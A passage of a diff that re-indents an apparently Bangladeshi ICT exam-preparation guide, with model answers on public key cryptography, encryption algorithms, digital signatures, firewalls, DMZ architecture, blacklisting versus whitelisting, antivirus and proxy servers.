-    - Anyone can encrypt to the receiver, but only the receiver can read it.
+   The key pair:
+     PUBLIC key  - published to everyone, used to LOCK
+     PRIVATE key - never leaves the owner, used to UNLOCK
+     Knowing the public key does not reveal the private key, because
+     recovering it would require factoring a very large number (RSA) or
+     solving the discrete logarithm problem (ECC).
+   ```
+   - Anyone can encrypt to the receiver, but only the receiver can read it.
 
-    For authentication — digital signature
-    - The sender hashes the message and encrypts the digest with their PRIVATE key.
-    - The receiver decrypts it with the sender's PUBLIC key and compares it with a freshly computed hash.
-    - A match proves the sender's identity and that the message is unaltered.
+   For authentication — digital signature
+   - The sender hashes the message and encrypts the digest with their PRIVATE key.
+   - The receiver decrypts it with the sender's PUBLIC key and compares it with a freshly computed hash.
+   - A match proves the sender's identity and that the message is unaltered.
 
-    Why it is secure
-    - It relies on mathematical problems that are easy in one direction and hard in reverse: factoring large primes (RSA), the discrete logarithm problem (Diffie-Hellman), or the elliptic curve discrete logarithm problem (ECC).
+   Why it is secure
+   - It relies on mathematical problems that are easy in one direction and hard in reverse: factoring large primes (RSA), the discrete logarithm problem (Diffie-Hellman), or the elliptic curve discrete logarithm problem (ECC).
 
-    Practical use
-    - HTTPS/TLS, SSH, PGP email, digital certificates, code signing, blockchain wallets.
-    - Because it is slow, it is used only to exchange a symmetric session key or to sign a small hash, never to encrypt bulk data directly.
+   Practical use
+   - HTTPS/TLS, SSH, PGP email, digital certificates, code signing, blockchain wallets.
+   - Because it is slow, it is used only to exchange a symmetric session key or to sign a small hash, never to encrypt bulk data directly.
 
    কীভাবে কাজ করে
    ![Public key cryptography: the sender encrypts with the receiver's public key and only the receiver's private key can decrypt](images/public-key-encryption-gfg.jpg)
@@ -2229,52 +2229,52 @@ Answer: Public key cryptography works by giving every user a mathematically link
 | Produced by | the user or the application | the encryption algorithm |
 | Example | `Account balance is 50000` | `X8#kL2p@9mQ!vZ` |
 
-    The relationship
-    ```
-    Plaintext --[ Encryption + Key ]--> Ciphertext --[ Decryption + Key ]--> Plaintext
-      readable                           unreadable                          readable
-    ```
+   The relationship
+   ```
+   Plaintext --[ Encryption + Key ]--> Ciphertext --[ Decryption + Key ]--> Plaintext
+     readable                           unreadable                          readable
+   ```
 
-    Two further points worth adding
-    - **Plaintext does not mean "text".** A photograph, a video or a database file is "plaintext" to a cryptographer — it simply means the data in its original, usable form.
-    - **Good ciphertext should look random.** If the ciphertext still shows the patterns of the original — repeated blocks, visible structure — the cipher or the mode is weak. This is exactly why the ECB block mode is avoided: encrypting an image with ECB leaves the picture faintly visible in the ciphertext.
+   Two further points worth adding
+   - **Plaintext does not mean "text".** A photograph, a video or a database file is "plaintext" to a cryptographer — it simply means the data in its original, usable form.
+   - **Good ciphertext should look random.** If the ciphertext still shows the patterns of the original — repeated blocks, visible structure — the cipher or the mode is weak. This is exactly why the ECB block mode is avoided: encrypting an image with ECB leaves the picture faintly visible in the ciphertext.
 
-    The security principle behind the distinction
-    - Sensitive data should exist as **plaintext only inside the trusted endpoint that is authorised to process it**. Everywhere else — on the network, on disk, in backups, in log files — it should exist as **ciphertext**.
+   The security principle behind the distinction
+   - Sensitive data should exist as **plaintext only inside the trusted endpoint that is authorised to process it**. Everywhere else — on the network, on disk, in backups, in log files — it should exist as **ciphertext**.
 
-    Points to note
-    - Related terms: the **key** is the secret input; the **cipher** is the algorithm; **cryptanalysis** is the attempt to recover plaintext without the key.
-    - A **known-plaintext attack** is one where the attacker already has some plaintext and its matching ciphertext and uses the pair to attack the key — which is why a cipher must stay secure even then.
+   Points to note
+   - Related terms: the **key** is the secret input; the **cipher** is the algorithm; **cryptanalysis** is the attempt to recover plaintext without the key.
+   - A **known-plaintext attack** is one where the attacker already has some plaintext and its matching ciphertext and uses the pair to attack the key — which is why a cipher must stay secure even then.
 
 29. **(ক) Data encryption বলতে কী বোঝায়? বহুল ব্যবহৃত কয়েকটি encryption পদ্ধতির নাম লিখুন।** *[16th NTRCA Lecturer (ICT) (ICT): 2019 compact it 1095 (ET: N/A)]*
 
 Answer:
 
-    (a) Data encryption
-    - The process of converting readable data into an unreadable coded form using a mathematical algorithm and a key, so that only authorised parties holding the correct key can read it.
-    - Its purpose is to protect confidentiality of data both in transit (moving over a network) and at rest (stored on disk or in a database).
+   (a) Data encryption
+   - The process of converting readable data into an unreadable coded form using a mathematical algorithm and a key, so that only authorised parties holding the correct key can read it.
+   - Its purpose is to protect confidentiality of data both in transit (moving over a network) and at rest (stored on disk or in a database).
 
-    (b) Widely used encryption methods
+   (b) Widely used encryption methods
 
-    Symmetric key algorithms
-    - AES (Advanced Encryption Standard) — the current global standard. 128-bit blocks with 128/192/256-bit keys.
-    - DES (Data Encryption Standard) — the 1977 standard, now broken due to its 56-bit key.
-    - 3DES (Triple DES) — DES applied three times; deprecated.
-    - Blowfish and Twofish — free, well-regarded alternatives.
-    - RC4 — a stream cipher, now removed from TLS as insecure.
+   Symmetric key algorithms
+   - AES (Advanced Encryption Standard) — the current global standard. 128-bit blocks with 128/192/256-bit keys.
+   - DES (Data Encryption Standard) — the 1977 standard, now broken due to its 56-bit key.
+   - 3DES (Triple DES) — DES applied three times; deprecated.
+   - Blowfish and Twofish — free, well-regarded alternatives.
+   - RC4 — a stream cipher, now removed from TLS as insecure.
 
-    Asymmetric key algorithms
-    - RSA — the most widely used public key algorithm, based on prime factorisation.
-    - ECC (Elliptic Curve Cryptography) — the same security as RSA with much smaller keys, used on mobile devices.
-    - Diffie-Hellman — key exchange only.
-    - DSA / ECDSA — digital signatures only.
+   Asymmetric key algorithms
+   - RSA — the most widely used public key algorithm, based on prime factorisation.
+   - ECC (Elliptic Curve Cryptography) — the same security as RSA with much smaller keys, used on mobile devices.
+   - Diffie-Hellman — key exchange only.
+   - DSA / ECDSA — digital signatures only.
 
-    Hash functions (one-way, keyless)
-    - SHA-256, SHA-512 — secure and standard.
-    - MD5, SHA-1 — broken, no longer acceptable for security.
-    - bcrypt, Argon2 — deliberately slow, designed for password storage.
+   Hash functions (one-way, keyless)
+   - SHA-256, SHA-512 — secure and standard.
+   - MD5, SHA-1 — broken, no longer acceptable for security.
+   - bcrypt, Argon2 — deliberately slow, designed for password storage.
 
-    - Practical note: real systems use hybrid encryption — RSA or ECDH to exchange a key, then AES to protect the data.
+   - Practical note: real systems use hybrid encryption — RSA or ECDH to exchange a key, then AES to protect the data.
 
    পদ্ধতিগুলো কোথায় বসে
    ![Symmetric and asymmetric encryption shown together with how their keys are used](images/symmetric-vs-asymmetric-gfg.webp)
@@ -2285,51 +2285,51 @@ Answer:
 
 Answer:
 
-    (a) Public key encryption
-    - An encryption scheme using a mathematically linked key pair: a PUBLIC key distributed openly and a PRIVATE key kept secret.
-    - A message encrypted with the receiver's public key can be decrypted only by the receiver's private key, so no secret has to be shared in advance.
-    - Algorithms: RSA, ECC, Diffie-Hellman, DSA.
+   (a) Public key encryption
+   - An encryption scheme using a mathematically linked key pair: a PUBLIC key distributed openly and a PRIVATE key kept secret.
+   - A message encrypted with the receiver's public key can be decrypted only by the receiver's private key, so no secret has to be shared in advance.
+   - Algorithms: RSA, ECC, Diffie-Hellman, DSA.
 
-    (b) Digital signature
-    - An electronic mechanism that proves who created a message and that it has not been altered. It uses the key pair in the REVERSE direction from encryption — sign with the private key, verify with the public key.
+   (b) Digital signature
+   - An electronic mechanism that proves who created a message and that it has not been altered. It uses the key pair in the REVERSE direction from encryption — sign with the private key, verify with the public key.
 
-    ![Creating and verifying a digital signature: the document is hashed into a digest, the digest is encrypted with the sender's private key to produce the signature, and the receiver decrypts it with the sender's public key and compares it against a freshly computed hash of the received document](images/digital-signature-gfg.webp)
+   ![Creating and verifying a digital signature: the document is hashed into a digest, the digest is encrypted with the sender's private key to produce the signature, and the receiver decrypts it with the sender's public key and compares it against a freshly computed hash of the received document](images/digital-signature-gfg.webp)
 
-    *Only the digest is signed, not the whole document — that is why signing a 100 MB file is as fast as signing a one-line message. (Diagram: GeeksforGeeks, "Digital Signatures and Certificates".)*
+   *Only the digest is signed, not the whole document — that is why signing a 100 MB file is as fast as signing a one-line message. (Diagram: GeeksforGeeks, "Digital Signatures and Certificates".)*
 
-    Example — a bank loan approval letter
-    - The branch manager writes the approval letter and signs it digitally with his private key.
-    - The head office receives the letter plus the signature.
-    - It hashes the received letter and separately decrypts the signature with the manager's public key.
-    - If both digests match, head office knows (a) the letter really came from that manager, (b) not a word has been changed, and (c) the manager cannot later deny sending it.
-    - If even one character of the letter were altered in transit, the two digests would differ completely (the avalanche effect) and the signature would fail.
+   Example — a bank loan approval letter
+   - The branch manager writes the approval letter and signs it digitally with his private key.
+   - The head office receives the letter plus the signature.
+   - It hashes the received letter and separately decrypts the signature with the manager's public key.
+   - If both digests match, head office knows (a) the letter really came from that manager, (b) not a word has been changed, and (c) the manager cannot later deny sending it.
+   - If even one character of the letter were altered in transit, the two digests would differ completely (the avalanche effect) and the signature would fail.
 
-    Three guarantees provided
-    - Authentication — only the holder of the private key could have produced the signature.
-    - Integrity — any change to the document breaks the match.
-    - Non-repudiation — the sender cannot deny having signed it.
+   Three guarantees provided
+   - Authentication — only the holder of the private key could have produced the signature.
+   - Integrity — any change to the document breaks the match.
+   - Non-repudiation — the sender cannot deny having signed it.
 
 31. **b) What is a digital signature? And why is that important?** *[Ministry of Finance Programmer 2013 compact it 1272 (ET: N/A)]*
 
 Answer: A digital signature is a cryptographic value attached to a digital document that proves who created it and that it has not been altered since. It is created by hashing the document and encrypting that hash with the signer's PRIVATE key.
 
-    How it works in brief
-    - Sign: `Signature = Encrypt(Hash(document), sender's private key)`
-    - Verify: decrypt the signature with the sender's public key to recover the hash, independently hash the received document, and compare. A match confirms validity.
+   How it works in brief
+   - Sign: `Signature = Encrypt(Hash(document), sender's private key)`
+   - Verify: decrypt the signature with the sender's public key to recover the hash, independently hash the received document, and compare. A match confirms validity.
 
-    Why it is important
+   Why it is important
 
-    - Authentication — it proves the identity of the sender. Only the holder of the private key could have produced that signature.
-    - Integrity — any change to the document, even a single character, breaks the hash match, so tampering is immediately detected.
-    - Non-repudiation — the signer cannot later deny having signed, because nobody else holds the private key. This is the property a handwritten signature is supposed to provide, and it is what makes digital contracts enforceable.
-    - Legal validity — recognised by law. In Bangladesh, digital signatures are legally valid under the ICT Act 2006, with licensed Certifying Authorities issuing certificates under the Controller of Certifying Authorities (CCA).
-    - Efficiency — documents are signed and transmitted in seconds, removing courier time, printing and physical storage.
-    - Cost saving — no paper, no postage, no physical archive.
+   - Authentication — it proves the identity of the sender. Only the holder of the private key could have produced that signature.
+   - Integrity — any change to the document, even a single character, breaks the hash match, so tampering is immediately detected.
+   - Non-repudiation — the signer cannot later deny having signed, because nobody else holds the private key. This is the property a handwritten signature is supposed to provide, and it is what makes digital contracts enforceable.
+   - Legal validity — recognised by law. In Bangladesh, digital signatures are legally valid under the ICT Act 2006, with licensed Certifying Authorities issuing certificates under the Controller of Certifying Authorities (CCA).
+   - Efficiency — documents are signed and transmitted in seconds, removing courier time, printing and physical storage.
+   - Cost saving — no paper, no postage, no physical archive.
 
-    Where it is used
-    - SSL/TLS certificates that secure every HTTPS website, signed software updates (so malware cannot pose as a legitimate update), e-tendering and e-GP, income tax and VAT returns, banking instructions, and blockchain transactions.
+   Where it is used
+   - SSL/TLS certificates that secure every HTTPS website, signed software updates (so malware cannot pose as a legitimate update), e-tendering and e-GP, income tax and VAT returns, banking instructions, and blockchain transactions.
 
-    - Important distinction: a digital signature is cryptographic and verifiable; a scanned image of a handwritten signature (an "electronic signature") is neither — it can be copied and pasted onto any document.
+   - Important distinction: a digital signature is cryptographic and verifiable; a scanned image of a handwritten signature (an "electronic signature") is neither — it can be copied and pasted onto any document.
 
    What a digital signature proves
    ![The digital signature process: the sender hashes the message and encrypts the hash with their private key; the receiver decrypts it with the sender's public key and compares it against a freshly computed hash](images/digital-signature-gfg.webp)
@@ -2596,18 +2596,18 @@ Answer:
 
 Answer: The primary function of a firewall is to filter network traffic — inspecting every packet entering or leaving a network and allowing or blocking it according to a defined rule set.
 
-    Its specific functions
-    - Traffic filtering — permit or deny based on source and destination IP, port and protocol.
-    - Access control — enforce which users and systems may reach which resources.
-    - Connection state tracking — a stateful firewall records active sessions so return traffic is recognised as legitimate.
-    - Network Address Translation (NAT) — hides internal addresses behind a public IP.
-    - Logging and alerting — records all connections and raises alerts on policy violations.
-    - VPN termination — establishes and manages encrypted tunnels for remote access.
-    - Application control (NGFW) — identifies and controls specific applications regardless of port.
-    - Intrusion prevention (NGFW) — detects and blocks known attack signatures.
-    - Content and URL filtering — blocks access to prohibited categories of website.
+   Its specific functions
+   - Traffic filtering — permit or deny based on source and destination IP, port and protocol.
+   - Access control — enforce which users and systems may reach which resources.
+   - Connection state tracking — a stateful firewall records active sessions so return traffic is recognised as legitimate.
+   - Network Address Translation (NAT) — hides internal addresses behind a public IP.
+   - Logging and alerting — records all connections and raises alerts on policy violations.
+   - VPN termination — establishes and manages encrypted tunnels for remote access.
+   - Application control (NGFW) — identifies and controls specific applications regardless of port.
+   - Intrusion prevention (NGFW) — detects and blocks known attack signatures.
+   - Content and URL filtering — blocks access to prohibited categories of website.
 
-    - In one line: a firewall is the enforcement point where a written security policy becomes an actual technical control.
+   - In one line: a firewall is the enforcement point where a written security policy becomes an actual technical control.
 
    What it actually does
    ![A firewall inspecting traffic between the internal network and the internet against its rule set](images/firewall-gfg.webp)
@@ -2737,95 +2737,95 @@ Answer: A firewall is a network security system that monitors and controls incom
 
 Answer: In a data centre, a DMZ is a separate, isolated network segment that hosts the servers which must be reachable from the internet, kept apart from the internal trusted network by firewalls.
 
-    Diagram
-    ```
-                                 INTERNET
-                                     |
-                            +-----------------+
-                            |   Edge Router   |
-                            +-----------------+
-                                     |
-                       +---------------------------+
-                       |  External Firewall / NGFW |
-                       +---------------------------+
-                                     |
-                            +-----------------+
-                            |  Load Balancer  |
-                            +-----------------+
-                                     |
-                            +-----------------+
-                            |   DMZ Switch    |
-                            +-----------------+
-                       /         |         |        \
-                  Web-1      Web-2      Mail      Public DNS
-                  server     server     server      server
-                                     |
-                       +---------------------------+
-                       |  Internal Firewall        |
-                       +---------------------------+
-                                     |
-                            +-----------------+
-                            |   Core Switch   |
-                            +-----------------+
-                          /          |          \
-                 Application     Database     Backup /
-                   servers        cluster     storage (SAN)
+   Diagram
+   ```
+                                INTERNET
+                                    |
+                           +-----------------+
+                           |   Edge Router   |
+                           +-----------------+
+                                    |
+                      +---------------------------+
+                      |  External Firewall / NGFW |
+                      +---------------------------+
+                                    |
+                           +-----------------+
+                           |  Load Balancer  |
+                           +-----------------+
+                                    |
+                           +-----------------+
+                           |   DMZ Switch    |
+                           +-----------------+
+                      /         |         |        \
+                 Web-1      Web-2      Mail      Public DNS
+                 server     server     server      server
+                                    |
+                      +---------------------------+
+                      |  Internal Firewall        |
+                      +---------------------------+
+                                    |
+                           +-----------------+
+                           |   Core Switch   |
+                           +-----------------+
+                         /          |          \
+                Application     Database     Backup /
+                  servers        cluster     storage (SAN)
 
-    Network devices in this system
-      Edge router, external firewall (NGFW with IPS/IDS), load balancer,
-      DMZ switch, internal firewall, core switch, access switches,
-      web / mail / DNS servers, application servers, database cluster,
-      SAN or NAS storage, and out-of-band management switch.
-    ```
+   Network devices in this system
+     Edge router, external firewall (NGFW with IPS/IDS), load balancer,
+     DMZ switch, internal firewall, core switch, access switches,
+     web / mail / DNS servers, application servers, database cluster,
+     SAN or NAS storage, and out-of-band management switch.
+   ```
 
-    Network devices in this system
+   Network devices in this system
 
-    | Device | Role |
-    |---|---|
-    | Edge router | Connects to the ISP, performs initial routing and basic filtering |
-    | External firewall (NGFW) | Controls all traffic between internet and DMZ; runs IPS and application control |
-    | Load balancer | Distributes incoming requests across web servers, and provides SSL offloading |
-    | Reverse proxy / WAF | Terminates client connections and inspects HTTP for application attacks |
-    | DMZ switch | Layer 2 connectivity within the DMZ, with VLAN separation |
-    | Internal firewall | Controls the DMZ-to-internal path; the critical containment boundary |
-    | Core switch | High-speed backbone of the internal network |
-    | IDS/IPS sensors | Monitor traffic on a mirror port for intrusion |
-    | VPN concentrator | Terminates remote-access and site-to-site tunnels |
-    | SIEM collector | Aggregates logs from every device |
+   | Device | Role |
+   |---|---|
+   | Edge router | Connects to the ISP, performs initial routing and basic filtering |
+   | External firewall (NGFW) | Controls all traffic between internet and DMZ; runs IPS and application control |
+   | Load balancer | Distributes incoming requests across web servers, and provides SSL offloading |
+   | Reverse proxy / WAF | Terminates client connections and inspects HTTP for application attacks |
+   | DMZ switch | Layer 2 connectivity within the DMZ, with VLAN separation |
+   | Internal firewall | Controls the DMZ-to-internal path; the critical containment boundary |
+   | Core switch | High-speed backbone of the internal network |
+   | IDS/IPS sensors | Monitor traffic on a mirror port for intrusion |
+   | VPN concentrator | Terminates remote-access and site-to-site tunnels |
+   | SIEM collector | Aggregates logs from every device |
 
-    Why the DMZ matters
-    - Public servers MUST be reachable and are therefore the most likely to be compromised. Placing them in a DMZ means a successful attack on the web server does not automatically give access to the core banking database.
+   Why the DMZ matters
+   - Public servers MUST be reachable and are therefore the most likely to be compromised. Placing them in a DMZ means a successful attack on the web server does not automatically give access to the core banking database.
 
 14. **DMZ and firewall placement in a diagram. (Approximate)** *[MGMCL Assistant Manager (ICT) 20.05.2022 compact it 651 (ET: BUET)]*
 
 Answer: Two standard architectures.
 
-    Design A — dual firewall (screened subnet), the more secure option
-    ![A dual-firewall DMZ: the untrusted internet reaches an external firewall, then the semi-trusted DMZ holding the web, mail, DNS and FTP servers, then an internal firewall, and finally the trusted internal LAN](images/dmz-architecture.png)
+   Design A — dual firewall (screened subnet), the more secure option
+   ![A dual-firewall DMZ: the untrusted internet reaches an external firewall, then the semi-trusted DMZ holding the web, mail, DNS and FTP servers, then an internal firewall, and finally the trusted internal LAN](images/dmz-architecture.png)
 
-    *Three zones, two firewalls: untrusted → semi-trusted → trusted. Traffic from the internet may enter the DMZ but can never reach the LAN in one step. (Diagram: GeeksforGeeks, "What is DMZ (Demilitarized Zone)?".)*
-    - Two firewalls, ideally from different vendors so a single vulnerability cannot defeat both.
-    - An attacker who compromises a DMZ server still faces a second firewall before reaching the LAN.
+   *Three zones, two firewalls: untrusted → semi-trusted → trusted. Traffic from the internet may enter the DMZ but can never reach the LAN in one step. (Diagram: GeeksforGeeks, "What is DMZ (Demilitarized Zone)?".)*
+   - Two firewalls, ideally from different vendors so a single vulnerability cannot defeat both.
+   - An attacker who compromises a DMZ server still faces a second firewall before reaching the LAN.
 
-    Design B — single firewall with three legs (three-legged DMZ)
-    ```
-              Internet
-                 |
-            +----------+
-            | Firewall |
-            +----------+
-             /        \
-          DMZ          Internal LAN
-    (Web, Mail, DNS)   (DB, workstations)
-    ```
-    - One firewall with three interfaces: external, DMZ and internal. Cheaper, but the single device is a single point of failure.
+   Design B — single firewall with three legs (three-legged DMZ)
+   ```
+             Internet
+                |
+           +----------+
+           | Firewall |
+           +----------+
+            /        \
+         DMZ          Internal LAN
+   (Web, Mail, DNS)   (DB, workstations)
+   ```
+   - One firewall with three interfaces: external, DMZ and internal. Cheaper, but the single device is a single point of failure.
 
-    Rule principles for either design
-    - Internet → DMZ: allow ONLY the specific service ports (80, 443, 25, 53).
-    - Internet → Internal LAN: DENY everything.
-    - DMZ → Internal LAN: deny by default; allow only one restricted path, such as the web server to the database on one port.
-    - Internal LAN → Internet: allow outbound through a proxy.
-    - Default action for anything not matched: DENY.
+   Rule principles for either design
+   - Internet → DMZ: allow ONLY the specific service ports (80, 443, 25, 53).
+   - Internet → Internal LAN: DENY everything.
+   - DMZ → Internal LAN: deny by default; allow only one restricted path, such as the web server to the database on one port.
+   - Internal LAN → Internet: allow outbound through a proxy.
+   - Default action for anything not matched: DENY.
 
 15. **What is Blacklist and Whitelist? Write down the difference between Black list and White list.** *[SPCB Sub-Assistant Programmer 2022 compact it 737 (ET: N/A)]*
 
@@ -2833,67 +2833,67 @@ Answer:
     - Blacklist — a list of entities that are explicitly BLOCKED. Everything else is allowed by default.
     - Whitelist — a list of entities that are explicitly ALLOWED. Everything else is blocked by default.
 
-    | Point | Blacklist | Whitelist |
-    |---|---|---|
-    | Default action | Allow | Deny |
-    | The list contains | What is forbidden | What is permitted |
-    | Security level | Lower | Much higher |
-    | Protection against unknown threats | None — a new threat is not on the list, so it is allowed | Full — anything unknown is blocked |
-    | Maintenance effort | Constant — the list must grow with every new threat | Higher at setup, lower afterwards |
-    | Flexibility | High — users can access anything not listed | Low — every legitimate need must be approved |
-    | False positives | Few | Many, especially at first |
-    | Usability | Convenient | Restrictive, can frustrate users |
-    | Examples | Antivirus signature lists, spam blocklists, blocked-website lists | Application whitelisting, IP whitelisting for admin access, permitted-software lists |
+   | Point | Blacklist | Whitelist |
+   |---|---|---|
+   | Default action | Allow | Deny |
+   | The list contains | What is forbidden | What is permitted |
+   | Security level | Lower | Much higher |
+   | Protection against unknown threats | None — a new threat is not on the list, so it is allowed | Full — anything unknown is blocked |
+   | Maintenance effort | Constant — the list must grow with every new threat | Higher at setup, lower afterwards |
+   | Flexibility | High — users can access anything not listed | Low — every legitimate need must be approved |
+   | False positives | Few | Many, especially at first |
+   | Usability | Convenient | Restrictive, can frustrate users |
+   | Examples | Antivirus signature lists, spam blocklists, blocked-website lists | Application whitelisting, IP whitelisting for admin access, permitted-software lists |
 
-    - Whitelisting is fundamentally more secure because it implements default deny. A blacklist can only stop what is already known, which is why it fails against zero-day attacks.
-    - In practice both are used together: whitelist for high-security zones such as a bank's server network, and blacklist for general user internet access where whitelisting would be unmanageable.
+   - Whitelisting is fundamentally more secure because it implements default deny. A blacklist can only stop what is already known, which is why it fails against zero-day attacks.
+   - In practice both are used together: whitelist for high-security zones such as a bank's server network, and blacklist for general user internet access where whitelisting would be unmanageable.
 
 16. **Difference between blacklisting and whitelisting. Which is more secure and why?** *[PGCB Assistant Engineer (CSE) 30.09.2021 compact it 864 (ET: BUET)]*
 
 Answer:
 
-    | Point | Blacklisting | Whitelisting |
-    |---|---|---|
-    | Approach | Deny what is known bad, allow everything else | Allow what is known good, deny everything else |
-    | Default policy | Permit | Deny |
-    | Unknown item | Allowed | Blocked |
-    | Zero-day protection | None | Strong |
-    | Maintenance | Continuous — must chase every new threat | Front-loaded — approve the known-good set once |
-    | Usability | Convenient for users | Restrictive; every new requirement needs approval |
-    | Best for | Open environments, general web browsing | High-security zones, servers, ICS, ATMs, kiosks |
+   | Point | Blacklisting | Whitelisting |
+   |---|---|---|
+   | Approach | Deny what is known bad, allow everything else | Allow what is known good, deny everything else |
+   | Default policy | Permit | Deny |
+   | Unknown item | Allowed | Blocked |
+   | Zero-day protection | None | Strong |
+   | Maintenance | Continuous — must chase every new threat | Front-loaded — approve the known-good set once |
+   | Usability | Convenient for users | Restrictive; every new requirement needs approval |
+   | Best for | Open environments, general web browsing | High-security zones, servers, ICS, ATMs, kiosks |
 
-    Whitelisting is significantly more secure. Reasons:
+   Whitelisting is significantly more secure. Reasons:
 
-    - It implements default deny, the fundamental principle of secure design. Anything not explicitly approved cannot run or connect.
-    - It stops unknown and zero-day threats. A blacklist can only block what has already been identified and catalogued; a brand-new malware sample is simply not on it, so it passes.
-    - The problem is bounded. The set of legitimate applications in an organisation is finite and knowable; the set of malicious ones is infinite and grows daily. Defending a finite set is achievable; chasing an infinite one is not.
-    - It resists polymorphic malware, which changes its signature specifically to evade blacklists.
-    - Failure mode is safe. If the whitelist is incomplete, something legitimate is blocked — inconvenient but harmless. If a blacklist is incomplete, something malicious runs — which is a breach.
+   - It implements default deny, the fundamental principle of secure design. Anything not explicitly approved cannot run or connect.
+   - It stops unknown and zero-day threats. A blacklist can only block what has already been identified and catalogued; a brand-new malware sample is simply not on it, so it passes.
+   - The problem is bounded. The set of legitimate applications in an organisation is finite and knowable; the set of malicious ones is infinite and grows daily. Defending a finite set is achievable; chasing an infinite one is not.
+   - It resists polymorphic malware, which changes its signature specifically to evade blacklists.
+   - Failure mode is safe. If the whitelist is incomplete, something legitimate is blocked — inconvenient but harmless. If a blacklist is incomplete, something malicious runs — which is a breach.
 
-    Why blacklisting is still used
-    - Whitelisting is impractical where legitimate need is unpredictable, such as general internet browsing for thousands of users.
-    - Real deployments combine both: application whitelisting on servers and ATMs, blacklisting for user web access, with a firewall applying default-deny at the network layer.
+   Why blacklisting is still used
+   - Whitelisting is impractical where legitimate need is unpredictable, such as general internet browsing for thousands of users.
+   - Real deployments combine both: application whitelisting on servers and ATMs, blacklisting for user web access, with a firewall applying default-deny at the network layer.
 
 17. **Write difference between Antivirus and Firewall.** *[BREB Assistant General Manager (IT) 2021 compact it 934 (ET: N/A)]*
 
 Answer:
 
-    | Point | Firewall | Antivirus |
-    |---|---|---|
-    | What it protects | The NETWORK — traffic entering and leaving | The HOST — files and programs on the machine |
-    | Operates on | Network packets | Files, memory, running processes |
-    | Position | At the network boundary, or on the host | Installed on each individual computer |
-    | Threat handled | Unauthorised network access, port scanning, intrusion attempts | Virus, worm, trojan, ransomware, spyware |
-    | Method | Rule-based filtering by IP, port and protocol | Signature matching, heuristics, behaviour analysis |
-    | Timing | Blocks the threat BEFORE it enters | Detects and removes AFTER the file has arrived |
-    | Can it remove an infection | No | Yes — quarantine and delete |
-    | Type | Hardware or software | Software only |
-    | Updates needed | Rule changes | Frequent virus definition updates |
+   | Point | Firewall | Antivirus |
+   |---|---|---|
+   | What it protects | The NETWORK — traffic entering and leaving | The HOST — files and programs on the machine |
+   | Operates on | Network packets | Files, memory, running processes |
+   | Position | At the network boundary, or on the host | Installed on each individual computer |
+   | Threat handled | Unauthorised network access, port scanning, intrusion attempts | Virus, worm, trojan, ransomware, spyware |
+   | Method | Rule-based filtering by IP, port and protocol | Signature matching, heuristics, behaviour analysis |
+   | Timing | Blocks the threat BEFORE it enters | Detects and removes AFTER the file has arrived |
+   | Can it remove an infection | No | Yes — quarantine and delete |
+   | Type | Hardware or software | Software only |
+   | Updates needed | Rule changes | Frequent virus definition updates |
 
-    Why both are necessary
-    - A firewall cannot detect malware inside traffic it is configured to allow. A user downloading an infected file over permitted HTTPS passes the firewall entirely — the antivirus is what catches it on arrival.
-    - An antivirus cannot stop a network-level attack such as a port scan, a brute-force login attempt or a DDoS flood, because no file is involved.
-    - They cover different layers, which is why every security baseline requires both, plus patching and user awareness.
+   Why both are necessary
+   - A firewall cannot detect malware inside traffic it is configured to allow. A user downloading an infected file over permitted HTTPS passes the firewall entirely — the antivirus is what catches it on arrival.
+   - An antivirus cannot stop a network-level attack such as a port scan, a brute-force login attempt or a DDoS flood, because no file is involved.
+   - They cover different layers, which is why every security baseline requires both, plus patching and user awareness.
 
    Two different defences
    ![A firewall filtering network traffic at the boundary between the internal network and the internet](images/firewall-gfg.webp)
@@ -2904,87 +2904,87 @@ Answer:
 
 Answer: A firewall is a security device that filters network traffic between a trusted internal network and an untrusted external network, allowing or blocking packets according to a defined rule set.
 
-    LAN diagram with firewall
-    ```
-                              INTERNET
-                                  |
-                          +---------------+
-                          | Modem / ISP   |
-                          +---------------+
-                                  |
-                          +---------------+
-                          |    Router     |
-                          +---------------+
-                                  |
-                   +-----------------------------+
-                   |         F I R E W A L L     |   <- single entry point
-                   +-----------------------------+
-                                  |
-                          +---------------+
-                          |  Core Switch  |
-                          +---------------+
-                 /          |          |           \
-          File server   Print server   PC-1 ...    Wireless AP
-                                       PC-n          |
-                                                  laptops, phones
-    ```
+   LAN diagram with firewall
+   ```
+                             INTERNET
+                                 |
+                         +---------------+
+                         | Modem / ISP   |
+                         +---------------+
+                                 |
+                         +---------------+
+                         |    Router     |
+                         +---------------+
+                                 |
+                  +-----------------------------+
+                  |         F I R E W A L L     |   <- single entry point
+                  +-----------------------------+
+                                 |
+                         +---------------+
+                         |  Core Switch  |
+                         +---------------+
+                /          |          |           \
+         File server   Print server   PC-1 ...    Wireless AP
+                                      PC-n          |
+                                                 laptops, phones
+   ```
 
-    Key placement rule
-    - The firewall sits between the router and the internal switch, so every packet entering or leaving the LAN must pass through it. There is no path around it.
-    - If the organisation runs public servers, a third interface creates a DMZ, so those servers are separated from the internal LAN.
+   Key placement rule
+   - The firewall sits between the router and the internal switch, so every packet entering or leaving the LAN must pass through it. There is no path around it.
+   - If the organisation runs public servers, a third interface creates a DMZ, so those servers are separated from the internal LAN.
 
-    What the firewall enforces here
-    - Inbound from the internet: denied by default; only specific published services permitted.
-    - Outbound from the LAN: HTTP/HTTPS allowed, unnecessary protocols blocked.
-    - Wireless guests: separated onto their own VLAN with no access to servers.
-    - All connections logged for audit.
+   What the firewall enforces here
+   - Inbound from the internet: denied by default; only specific published services permitted.
+   - Outbound from the LAN: HTTP/HTTPS allowed, unnecessary protocols blocked.
+   - Wireless guests: separated onto their own VLAN with no access to servers.
+   - All connections logged for audit.
 
 19. **What is proxy server? Explain it.** *[BREB Assistant Junior Engineer (IT) 2019 compact it 1123 (ET: BREB)]*
 
 Answer: A proxy server is an intermediary that sits between a client and a destination server. The client sends its request to the proxy, the proxy forwards it on its own behalf, receives the response and returns it to the client. The destination server never sees the client directly.
 
-    ```
-    WITHOUT a proxy                    WITH a proxy server
-    ---------------                    -------------------
-    Client ---------> Web server       Client ---> PROXY ---> Web server
-    (the server sees                   (the server sees only the PROXY's IP;
-     the client's real IP)              the client's IP is hidden)
+   ```
+   WITHOUT a proxy                    WITH a proxy server
+   ---------------                    -------------------
+   Client ---------> Web server       Client ---> PROXY ---> Web server
+   (the server sees                   (the server sees only the PROXY's IP;
+    the client's real IP)              the client's IP is hidden)
 
-    The four steps
-      1. The client sends its request to the proxy instead of the server.
-      2. The proxy checks its CACHE. If the page is there and still fresh,
-         it answers immediately and the request never leaves the network.
-      3. Otherwise the proxy forwards the request in its OWN name.
